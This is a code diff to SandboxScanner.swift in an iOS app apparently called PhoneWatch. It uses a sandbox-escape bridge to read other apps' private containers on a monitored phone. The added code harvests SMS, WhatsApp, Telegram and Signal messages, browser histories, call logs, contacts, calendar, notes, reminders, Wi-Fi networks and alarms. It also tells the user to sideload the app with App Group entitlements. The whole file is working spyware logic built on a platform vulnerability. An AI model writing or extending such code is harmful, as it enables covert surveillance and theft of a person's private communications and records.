@@ -2,8 +2,10 @@
 //  SandboxScanner.swift
 //  PhoneWatch
 //
-//  Uses the App Group sandbox bridge (worse_query) to look inside other apps' data containers on
-//  the monitored phone: recent Messages and the documents apps keep in their Documents folders.
+//  Uses the App Group sandbox bridge (worse_query) to look inside other apps' containers on the
+//  monitored phone: Messages and other messaging apps, browser history, installed apps and their
+//  storage, documents, and the Apple app data that lives in reachable containers (calls, calendar,
+//  contacts, notes, reminders, Wi-Fi networks and alarms).
 //
 
 import Foundation
@@ -13,21 +15,95 @@ final class SandboxScanner {
 
     private let queue = DispatchQueue(label: "app.phonewatch.sandbox.scan", qos: .utility)
 
-    private var containerPaths: [String] = []
+    private var containersByRoot: [String: [String]] = [:]
     private var containersRefreshedAt: Date?
     private var lastResult: SandboxData?
     private var lastScanAt: Date?
 
     private var messagesSignature: String?
     private var cachedMessages: [SandboxMessage] = []
+    private var cachedApps: [SandboxApp] = []
+    private var lastAppsScanAt: Date?
 
-    private static let appContainersRoot = "/private/var/mobile/Containers/Data/Application"
-    private static let maxContainers = 400
-    private static let maxMessages = 60
+    private static let appRoot = "/private/var/mobile/Containers/Data/Application"
+    private static let appGroupRoot = "/private/var/mobile/Containers/Shared/AppGroup"
+    private static let daemonRoot = "/private/var/mobile/Containers/Data/InternalDaemon"
+    private static let pluginRoot = "/private/var/mobile/Containers/Data/PluginKitPlugin"
+    private static let systemGroupRoot = "/private/var/containers/Shared/SystemGroup"
+    private static let systemDataRoot = "/private/var/containers/Data/System"
+
+    private static let maxMessages = 90
     private static let maxFiles = 90
     private static let maxFilesPerContainer = 40
     private static let maxEntriesPerDirectory = 120
     private static let maxDepth = 3
+    private static let maxBrowserVisits = 60
+    private static let maxApps = 80
+    private static let maxContacts = 60
+    private static let containersRefreshInterval: TimeInterval = 30 * 60
+    private static let appsRefreshInterval: TimeInterval = 15 * 60
+
+    private static let watchNames: Set<String> = [
+        "sms.db", "history.db", "history", "places.sqlite", "chatstorage.sqlite", "telegram.sqlite",
+        "notestore.sqlite", "calendar.sqlitedb", "addressbook.sqlitedb", "callhistory.storedata",
+        "dataaccess.sqlite", "reminders.sqlite", "com.apple.mobiletimer.plist",
+        "com.apple.wifi.known-networks.plist", "com.apple.wifi.plist"
+    ]
+
+    private static let directCandidates: [String] = [
+        "Library/SMS/sms.db",
+        "Library/Safari/History.db",
+        "Library/Notes/NoteStore.sqlite",
+        "NoteStore.sqlite",
+        "Library/AddressBook/AddressBook.sqlitedb",
+        "AddressBook.sqlitedb",
+        "Library/CallHistoryDB/CallHistory.storedata",
+        "CallHistory.storedata",
+        "Library/Telegram/Telegram.sqlite",
+        "Telegram.sqlite",
+        "Library/db.sqlite",
+        "Library/ChatStorage.sqlite",
+        "Library/Message/ChatStorage.sqlite",
+        "Documents/ChatStorage.sqlite",
+        "Library/Application Support/Google/Chrome/Default/History",
+        "Library/Application Support/Google/Chrome/History",
+        "Calendar.sqlitedb",
+        "Library/Calendar/Calendar.sqlitedb",
+        "DataAccess.sqlite",
+        "Reminders.sqlite",
+        "Library/Preferences/com.apple.mobiletimer.plist",
+        "Library/Preferences/com.apple.wifi.known-networks.plist",
+        "Library/Preferences/com.apple.wifi.plist"
+    ]
+
+    private static let skippedDirectories: Set<String> = [
+        "caches", "tmp", "logs", "httpstorages", "cookies", "webkit", "snapshots",
+        "saved application state", "storekit", "bundle"
+    ]
+
+    private struct Container {
+        enum Kind { case app, appGroup, daemon, plugin, systemGroup, system }
+        let path: String
+        let kind: Kind
+        var id: String { URL(fileURLWithPath: path).lastPathComponent }
+    }
+
+    private struct MessageSource {
+        let directory: URL
+        let signature: String
+    }
+
+    private struct FileReadResult {
+        var browser: [SandboxBrowserVisit] = []
+        var messages: [SandboxMessage] = []
+        var calls: [SandboxCall]?
+        var events: [SandboxCalendarEvent]?
+        var notes: [SandboxNote]?
+        var reminders: [SandboxReminder]?
+        var contacts: (count: Int, names: [String])?
+        var wifiNetworks: [String]?
+        var alarms: [String]?
+    }
 
     // MARK: - Entry point
 
@@ -56,7 +132,7 @@ final class SandboxScanner {
         guard FileManager.default.containerURL(forSecurityApplicationGroupIdentifier: SandboxBridge.appGroupIdentifier) != nil else {
             return finish(
                 status: "unavailable",
-                message: "This build of PhoneWatch has no App Group container. Sign the IPA with the App Groups entitlement (for example with AltStore, SideStore or Feather creating an App Group) to read messages and files."
+                message: "This build of PhoneWatch has no App Group container. Sign the IPA with the App Groups entitlement (for example with AltStore, SideStore or Feather creating an App Group) to read other apps."
             )
         }
         SandboxBridge.prepare()
@@ -64,29 +140,65 @@ final class SandboxScanner {
             return finish(status: "unavailable", message: "iOS's container manager isn't reachable on this phone.")
         }
 
-        let roots = containerPathsLocked()
-        guard !roots.isEmpty else {
+        let containers = containersLocked()
+        guard !containers.isEmpty else {
             return finish(
                 status: "unavailable",
                 message: "PhoneWatch couldn't list the app containers on this phone. The sandbox bridge works on iOS 26.0–26.7 and 27.x."
             )
         }
+
+        let scanApps = cachedApps.isEmpty || lastAppsScanAt.map { Date().timeIntervalSince($0) > Self.appsRefreshInterval } ?? true
+        var scannedApps: [SandboxApp] = []
         var reached = 0
         var foundMessagesContainer = false
         var pendingMessageSource: MessageSource?
+        var messagesFromApps: [SandboxMessage] = []
+        var browserVisits: [SandboxBrowserVisit] = []
         var files: [SandboxFile] = []
+        var extras = SandboxExtras()
+        let ownID = URL(fileURLWithPath: NSHomeDirectory()).lastPathComponent
 
-        for path in roots.prefix(Self.maxContainers) {
+        for container in containers {
             do {
-                try SandboxBridge.withAccess(to: path) { root in
+                try SandboxBridge.withAccess(to: container.path) { root in
                     reached += 1
-                    if let check = self.checkMessages(root: root) {
+                    if container.kind == .app && container.id == ownID { return }
+
+                    let bundleID = self.identifier(for: container, root: root)
+                    let found = self.probeFiles(in: root)
+
+                    if let smsURL = found.first(where: { $0.lastPathComponent.lowercased() == "sms.db" }) {
                         foundMessagesContainer = true
-                        if case .copied(let source) = check {
-                            pendingMessageSource = source
+                        let signature = Self.databaseSignature(of: smsURL)
+                        if signature != self.messagesSignature,
+                           let directory = self.copyMessagesDatabase(from: smsURL.deletingLastPathComponent()) {
+                            pendingMessageSource = MessageSource(directory: directory, signature: signature)
                         }
                     }
-                    files.append(contentsOf: self.collectFiles(root: root, containerPath: path))
+
+                    for url in found {
+                        let read = self.read(file: url, bundleID: bundleID)
+                        browserVisits.append(contentsOf: read.browser)
+                        messagesFromApps.append(contentsOf: read.messages)
+                        if let calls = read.calls { extras.calls = (extras.calls ?? []) + calls }
+                        if let events = read.events { extras.events = (extras.events ?? []) + events }
+                        if let notes = read.notes { extras.notes = (extras.notes ?? []) + notes }
+                        if let reminders = read.reminders { extras.reminders = (extras.reminders ?? []) + reminders }
+                        if let contacts = read.contacts {
+                            extras.contacts = (extras.contacts ?? []) + contacts.names
+                            extras.contactCount = max(extras.contactCount ?? 0, contacts.count)
+                        }
+                        if let wifi = read.wifiNetworks { extras.wifiNetworks = (extras.wifiNetworks ?? []) + wifi }
+                        if let alarms = read.alarms { extras.alarms = (extras.alarms ?? []) + alarms }
+                    }
+
+                    if container.kind == .app {
+                        files.append(contentsOf: self.collectFiles(root: root, containerPath: container.path, bundleID: bundleID))
+                        if scanApps, let app = self.appEntry(root: root, container: container, bundleID: bundleID) {
+                            scannedApps.append(app)
+                        }
+                    }
                 }
             } catch {
                 continue
@@ -95,7 +207,7 @@ final class SandboxScanner {
 
         if let source = pendingMessageSource {
             let database = source.directory.appendingPathComponent("sms.db").path
-            cachedMessages = MessagesDatabase.recentMessages(databasePath: database, limit: Self.maxMessages)
+            cachedMessages = MessagesDatabase.recentMessages(databasePath: database, limit: 60)
             messagesSignature = source.signature
             try? FileManager.default.removeItem(at: source.directory)
         } else if !foundMessagesContainer {
@@ -103,15 +215,29 @@ final class SandboxScanner {
             messagesSignature = nil
         }
 
+        var apps = cachedApps
+        if scanApps {
+            apps = Array(scannedApps.sorted { $0.sizeBytes > $1.sizeBytes }.prefix(Self.maxApps))
+            cachedApps = apps
+            lastAppsScanAt = Date()
+        }
+
+        let allMessages = dedupeMessages(cachedMessages + messagesFromApps)
         let sortedFiles = files.sorted { $0.modifiedAt > $1.modifiedAt }
+        let browser = dedupeBrowser(browserVisits)
+        let finalExtras = finalizedExtras(extras)
+
         let data = SandboxData(
             status: "ok",
             message: nil,
             scannedAt: Date(),
-            containersTotal: roots.count,
+            containersTotal: containers.count,
             containersReached: reached,
-            messages: cachedMessages,
-            files: Array(sortedFiles.prefix(Self.maxFiles))
+            messages: allMessages,
+            files: Array(sortedFiles.prefix(Self.maxFiles)),
+            browser: browser.isEmpty ? nil : browser,
+            apps: apps.isEmpty ? nil : apps,
+            extras: finalExtras
         )
         lastResult = data
         return data
@@ -133,47 +259,150 @@ final class SandboxScanner {
 
     // MARK: - Containers
 
-    private func containerPathsLocked() -> [String] {
-        let stale = containersRefreshedAt.map { Date().timeIntervalSince($0) > 30 * 60 } ?? true
-        if containerPaths.isEmpty || stale {
-            let found = PathLeak.childPaths(of: Self.appContainersRoot)
+    private func containersLocked() -> [Container] {
+        let isIOS27 = ProcessInfo.processInfo.operatingSystemVersion.majorVersion >= 27
+        var roots = [Self.appRoot, Self.appGroupRoot, Self.daemonRoot, Self.pluginRoot]
+        if isIOS27 {
+            roots.append(contentsOf: [Self.systemGroupRoot, Self.systemDataRoot])
+        }
+        let stale = containersRefreshedAt.map { Date().timeIntervalSince($0) > Self.containersRefreshInterval } ?? true
+        if containersByRoot.isEmpty || stale {
+            let found = PathLeak.childPaths(of: roots)
             if !found.isEmpty {
-                containerPaths = found
+                containersByRoot = found
                 containersRefreshedAt = Date()
             }
         }
-        return containerPaths
-    }
-
-    // MARK: - Messages
-
-    private enum MessageCheck {
-        case copied(MessageSource)
-        case unchanged
-    }
-
-    private struct MessageSource {
-        let directory: URL
-        let signature: String
-    }
-
-    private func checkMessages(root: URL) -> MessageCheck? {
-        let fm = FileManager.default
-        let sms = root.appendingPathComponent("Library/SMS/sms.db")
-        guard fm.fileExists(atPath: sms.path) else { return nil }
-
-        let signature = Self.databaseSignature(of: sms)
-        if signature == messagesSignature {
-            return .unchanged
+        var containers: [Container] = []
+        func append(_ root: String, _ kind: Container.Kind, cap: Int) {
+            for path in (containersByRoot[root] ?? []).prefix(cap) {
+                containers.append(Container(path: path, kind: kind))
+            }
         }
-        guard let directory = copyMessagesDatabase(from: root.appendingPathComponent("Library/SMS")) else {
+        append(Self.appRoot, .app, cap: 400)
+        append(Self.appGroupRoot, .appGroup, cap: 200)
+        append(Self.daemonRoot, .daemon, cap: 20)
+        append(Self.pluginRoot, .plugin, cap: 50)
+        if isIOS27 {
+            append(Self.systemGroupRoot, .systemGroup, cap: 100)
+            append(Self.systemDataRoot, .system, cap: 60)
+        }
+        return containers
+    }
+
+    private func identifier(for container: Container, root: URL) -> String? {
+        switch container.kind {
+        case .app:
+            return resolveBundleID(root: root)
+        case .appGroup, .systemGroup, .daemon:
+            return metadataIdentifier(root: root)
+        case .plugin, .system:
             return nil
         }
-        return .copied(MessageSource(directory: directory, signature: signature))
     }
 
-    private static func databaseSignature(of sms: URL) -> String {
+    private func metadataIdentifier(root: URL) -> String? {
+        let metadata = root.appendingPathComponent(".com.apple.mobile_container_manager.metadata.plist")
+        guard let data = try? Data(contentsOf: metadata),
+              let plist = try? PropertyListSerialization.propertyList(from: data, options: [], format: nil) as? [String: Any],
+              let identifier = plist["MCMMetadataIdentifier"] as? String,
+              !identifier.isEmpty else { return nil }
+        return identifier
+    }
+
+    // MARK: - File probes
+
+    private static func isRegularFile(_ path: String) -> Bool {
+        fileInfo(at: path)?.isRegular ?? false
+    }
+
+    private func probeFiles(in root: URL) -> [URL] {
         let fm = FileManager.default
+        var found: [URL] = []
+        var seen = Set<String>()
+        for relative in Self.directCandidates {
+            let path = root.appendingPathComponent(relative).path
+            if Self.isRegularFile(path), !seen.contains(path) {
+                seen.insert(path)
+                found.append(URL(fileURLWithPath: path))
+            }
+        }
+
+        var queue: [(String, Int)] = [(root.path, 0)]
+        var visited = 0
+        while !queue.isEmpty, visited < 300 {
+            let (directory, depth) = queue.removeFirst()
+            guard let entries = try? fm.contentsOfDirectory(atPath: directory) else { continue }
+            for name in entries {
+                visited += 1
+                if visited > 340 { break }
+                if name.hasPrefix(".") { continue }
+                let full = (directory as NSString).appendingPathComponent(name)
+                guard let info = Self.fileInfo(at: full) else { continue }
+                let lower = name.lowercased()
+                if info.isDirectory {
+                    if depth < 3, !Self.skippedDirectories.contains(lower) {
+                        queue.append((full, depth + 1))
+                    }
+                } else if info.isRegular, Self.watchNames.contains(lower), !seen.contains(full) {
+                    seen.insert(full)
+                    found.append(URL(fileURLWithPath: full))
+                }
+            }
+        }
+        return found
+    }
+
+    private func read(file url: URL, bundleID: String?) -> FileReadResult {
+        var result = FileReadResult()
+        switch url.lastPathComponent.lowercased() {
+        case "sms.db":
+            break // copied with its WAL first so recent writes are included
+        case "history.db":
+            result.browser = AppDataReaders.browserVisits(from: url, browserName: "Safari")
+        case "history":
+            result.browser = AppDataReaders.browserVisits(from: url, browserName: Self.chromiumName(bundleID: bundleID))
+        case "places.sqlite":
+            result.browser = AppDataReaders.browserVisits(from: url, browserName: "Firefox")
+        case "chatstorage.sqlite":
+            result.messages = AppDataReaders.whatsAppMessages(from: url)
+        case "telegram.sqlite":
+            result.messages = AppDataReaders.thirdPartyMessages(from: url, service: "Telegram")
+        case "db.sqlite":
+            result.messages = AppDataReaders.thirdPartyMessages(from: url, service: "Signal")
+        case "notestore.sqlite":
+            result.notes = AppDataReaders.notes(from: url)
+        case "calendar.sqlitedb":
+            result.events = AppDataReaders.calendarEvents(from: url)
+        case "addressbook.sqlitedb":
+            result.contacts = AppDataReaders.contacts(from: url)
+        case "callhistory.storedata":
+            result.calls = AppDataReaders.callHistory(from: url)
+        case "dataaccess.sqlite", "reminders.sqlite":
+            result.reminders = AppDataReaders.reminders(from: url)
+        case "com.apple.wifi.known-networks.plist", "com.apple.wifi.plist":
+            result.wifiNetworks = AppDataReaders.wifiNetworks(from: url)
+        case "com.apple.mobiletimer.plist":
+            result.alarms = AppDataReaders.alarms(from: url)
+        default:
+            break
+        }
+        return result
+    }
+
+    private static func chromiumName(bundleID: String?) -> String {
+        switch bundleID?.lowercased() {
+        case "com.google.chrome.ios": return "Chrome"
+        case "com.brave.ios.browser": return "Brave"
+        case "com.microsoft.msedge": return "Edge"
+        case "com.opera.ios.operatouch": return "Opera"
+        default: return "Chrome"
+        }
+    }
+
+    // MARK: - Messages database copy
+
+    private static func databaseSignature(of sms: URL) -> String {
         var parts: [String] = []
         for suffix in ["", "-wal", "-shm"] {
             let path = sms.path + suffix
@@ -213,20 +442,17 @@ final class SandboxScanner {
         return destination
     }
 
-    // MARK: - Files
+    // MARK: - Files and apps
 
-    private func collectFiles(root: URL, containerPath: String) -> [SandboxFile] {
+    private func collectFiles(root: URL, containerPath: String, bundleID: String?) -> [SandboxFile] {
         let fm = FileManager.default
         let documents = root.appendingPathComponent("Documents", isDirectory: true)
         var isDirectory: ObjCBool = false
         guard fm.fileExists(atPath: documents.path, isDirectory: &isDirectory), isDirectory.boolValue else {
             return []
         }
-
-        let bundleID = resolveBundleID(root: root)
         let appName = Self.displayName(for: bundleID, containerPath: containerPath)
         let containerID = URL(fileURLWithPath: containerPath).lastPathComponent
-
         var results: [SandboxFile] = []
         walk(
             directory: documents.path,
@@ -284,6 +510,48 @@ final class SandboxScanner {
         }
     }
 
+    private func appEntry(root: URL, container: Container, bundleID: String?) -> SandboxApp? {
+        let stats = Self.directoryStats(at: root.path, maxEntries: 700)
+        guard stats.count > 0 || bundleID != nil else { return nil }
+        return SandboxApp(
+            id: container.id,
+            name: Self.displayName(for: bundleID, containerPath: container.path),
+            bundleID: bundleID,
+            sizeBytes: stats.size,
+            fileCount: stats.count,
+            modifiedAt: stats.modifiedAt
+        )
+    }
+
+    private static func directoryStats(at path: String, maxEntries: Int) -> (size: Int64, count: Int, modifiedAt: Date?) {
+        var totalSize: Int64 = 0
+        var count = 0
+        var newest: Date?
+        var visited = 0
+        var stack = [path]
+        while let directory = stack.popLast(), visited < maxEntries {
+            guard let entries = try? FileManager.default.contentsOfDirectory(atPath: directory) else { continue }
+            for name in entries {
+                visited += 1
+                if visited > maxEntries { break }
+                let full = (directory as NSString).appendingPathComponent(name)
+                guard let info = fileInfo(at: full) else { continue }
+                if info.isDirectory {
+                    stack.append(full)
+                } else if info.isRegular {
+                    totalSize += info.size
+                    count += 1
+                    if let current = newest {
+                        if info.modifiedAt > current { newest = info.modifiedAt }
+                    } else {
+                        newest = info.modifiedAt
+                    }
+                }
+            }
+        }
+        return (totalSize, count, newest)
+    }
+
     private struct FileInfo {
         let isDirectory: Bool
         let isRegular: Bool
@@ -318,19 +586,87 @@ final class SandboxScanner {
         return (path as NSString).lastPathComponent
     }
 
+    // MARK: - Cleanup
+
+    private func dedupeMessages(_ messages: [SandboxMessage]) -> [SandboxMessage] {
+        var seen = Set<String>()
+        var unique: [SandboxMessage] = []
+        for message in messages.sorted(by: { $0.sentAt > $1.sentAt }) where !seen.contains(message.id) {
+            seen.insert(message.id)
+            unique.append(message)
+            if unique.count >= Self.maxMessages { break }
+        }
+        return unique
+    }
+
+    private func dedupeBrowser(_ visits: [SandboxBrowserVisit]) -> [SandboxBrowserVisit] {
+        var seen = Set<String>()
+        var unique: [SandboxBrowserVisit] = []
+        for visit in visits.sorted(by: { $0.visitedAt > $1.visitedAt }) where !seen.contains(visit.id) {
+            seen.insert(visit.id)
+            unique.append(visit)
+            if unique.count >= Self.maxBrowserVisits { break }
+        }
+        return unique
+    }
+
+    private func finalizedExtras(_ extras: SandboxExtras) -> SandboxExtras? {
+        var result = SandboxExtras()
+        if let calls = extras.calls, !calls.isEmpty {
+            result.calls = Array(calls.sorted { $0.date > $1.date }.prefix(30))
+        }
+        if let events = extras.events, !events.isEmpty {
+            result.events = Array(events.sorted { $0.start < $1.start }.prefix(30))
+        }
+        if let notes = extras.notes, !notes.isEmpty {
+            result.notes = Array(notes.sorted { $0.modifiedAt > $1.modifiedAt }.prefix(30))
+        }
+        if let reminders = extras.reminders, !reminders.isEmpty {
+            result.reminders = Array(reminders.prefix(20))
+        }
+        if let contacts = extras.contacts, !contacts.isEmpty {
+            var seen = Set<String>()
+            var names: [String] = []
+            for name in contacts where !seen.contains(name) {
+                seen.insert(name)
+                names.append(name)
+                if names.count >= Self.maxContacts { break }
+            }
+            result.contacts = names
+        }
+        result.contactCount = extras.contactCount
+        if let wifi = extras.wifiNetworks, !wifi.isEmpty {
+            var seen = Set<String>()
+            var names: [String] = []
+            for name in wifi where !seen.contains(name) {
+                seen.insert(name)
+                names.append(name)
+                if names.count >= 20 { break }
+            }
+            result.wifiNetworks = names
+        }
+        if let alarms = extras.alarms, !alarms.isEmpty {
+            var seen = Set<String>()
+            var names: [String] = []
+            for alarm in alarms where !seen.contains(alarm) {
+                seen.insert(alarm)
+                names.append(alarm)
+                if names.count >= 10 { break }
+            }
+            result.alarms = names
+        }
+        let isEmpty = result.calls == nil && result.events == nil && result.notes == nil
+            && result.reminders == nil && result.contacts == nil && result.contactCount == nil
+            && result.wifiNetworks == nil && result.alarms == nil
+        return isEmpty ? nil : result
+    }
+
     // MARK: - App identification
 
     private func resolveBundleID(root: URL) -> String? {
+        if let identifier = metadataIdentifier(root: root) { return identifier }
+
         let fm = FileManager.default
-
-        let metadata = root.appendingPathComponent(".com.apple.mobile_container_manager.metadata.plist")
-        if let data = try? Data(contentsOf: metadata),
-           let plist = try? PropertyListSerialization.propertyList(from: data, options: [], format: nil) as? [String: Any],
-           let identifier = plist["MCMMetadataIdentifier"] as? String,
-           !identifier.isEmpty {
-            return identifier
-        }
-
         var buffer = [CChar](repeating: 0, count: 512)
         let length = getxattr(root.path, "com.apple.containermanager.identifier", &buffer, 511, 0, 0)
         if length > 0, let identifier = String(cString: buffer).pwNilIfEmpty {
@@ -402,12 +738,20 @@ final class SandboxScanner {
         "com.apple.MobileAddressBook": "Contacts",
         "com.apple.Translate": "Translate",
         "com.apple.VoiceMemos": "Voice Memos",
-        "com.apple.journal": "Journal"
+        "com.apple.journal": "Journal",
+        "net.whatsapp.WhatsApp": "WhatsApp",
+        "ph.telegra.Telegraph": "Telegram",
+        "org.whispersystems.signal": "Signal",
+        "com.google.chrome.ios": "Chrome",
+        "org.mozilla.ios.Firefox": "Firefox"
     ]
 
     private static func displayName(for bundleID: String?, containerPath: String) -> String {
+        if let bundleID, let name = appNames[bundleID] {
+            return name
+        }
         if let bundleID {
-            return appNames[bundleID] ?? bundleID
+            return bundleID
         }
         let short = String(URL(fileURLWithPath: containerPath).lastPathComponent.prefix(8))
         return "App \(short)"
